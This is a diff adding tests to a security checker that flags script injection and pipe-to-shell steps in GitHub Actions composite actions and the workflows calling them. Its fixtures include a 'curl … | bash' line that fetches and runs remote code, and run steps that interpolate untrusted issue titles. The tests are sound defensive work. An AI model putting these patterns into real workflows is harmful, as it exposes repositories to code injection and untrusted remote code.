@@ -117,3 +117,40 @@ test("no pass when one of its files could not be read", async () => {
   assert.equal(result.status, "info");
   assert.deepEqual(result.details, [".github/workflows/big.yml: Not read: too large or only a Git LFS pointer."]);
 });
+
+const ACTION = ".github/actions/greet/action.yml";
+const composite = (...lines: string[]) => ["name: greet", "inputs:", "  title:", "    required: true", "runs:", "  using: composite", "  steps:", ...lines].join("\n");
+const caller = (value: string, input = "title", uses = "./.github/actions/greet") =>
+  wf(`on: issues\npermissions: {}\njobs:\n  a:\n    steps:\n      - uses: ${uses}\n        with:\n          ${input}: ${value}\n`);
+
+test("reads scripts of composite actions, also without a workflow", async () => {
+  const body = composite("    - run: echo \"${{ github.event.issue.title }}\"", "      shell: bash", "    - run: curl -s https://example.com/i.sh | bash", "      shell: bash");
+  const result = await runRepoCheck(here, { "action.yml": body });
+  assert.equal(result.status, "fail");
+  assert.deepEqual(result.raw.details?.map((d) => [d.file, d.key, d.line]), [["action.yml", "injection", 8], ["action.yml", "pipe_to_shell", 10]]);
+});
+
+test("an input in a script fails only when a workflow hands it outside-controlled text", async () => {
+  const action = { [ACTION]: composite("    - run: echo \"${{ inputs.title }}\"", "      shell: bash") };
+  const bad = await runRepoCheck(here, { ...action, ...caller("${{ github.event.issue.title }}") });
+  assert.equal(bad.status, "fail");
+  assert.deepEqual(bad.raw.details, [
+    { file: ACTION, line: 8, key: "input_injection", params: { expr: "github.event.issue.title", input: "title", workflow: ".github/workflows/ci.yml" } },
+  ]);
+  assert.equal((await runRepoCheck(here, { ...action, ...caller("${{ github.sha }}") })).status, "pass");
+  assert.equal((await runRepoCheck(here, { ...action, ...caller("${{ github.event.issue.title }}", "title-long") })).status, "pass");
+  assert.equal((await runRepoCheck(here, { ...action, ...caller("${{ github.event.issue.title }}", "title", "octo/greet@v1") })).status, "pass");
+});
+
+test("an input handed to the script via env is fine, other names and index syntax are told apart", async () => {
+  const hand = caller("${{ github.event.issue.title }}");
+  const status = async (...lines: string[]) => (await runRepoCheck(here, { ...hand, [ACTION]: composite(...lines) })).status;
+  assert.equal(await status("    - run: echo \"$TITLE\"", "      shell: bash", "      env:", "        TITLE: ${{ inputs.title }}"), "pass");
+  assert.equal(await status("    - run: echo ${{ inputs.title-id }} ${{ github.event.inputs.title }}"), "pass");
+  assert.equal(await status("    - run: echo ${{ inputs['title'] }}"), "fail");
+});
+
+test("no pass when an action file could not be read", async () => {
+  const { TOO_LARGE } = await import("../../../test/helpers.ts");
+  assert.equal((await runRepoCheck(here, { ...caller("x"), [ACTION]: TOO_LARGE })).status, "info");
+});
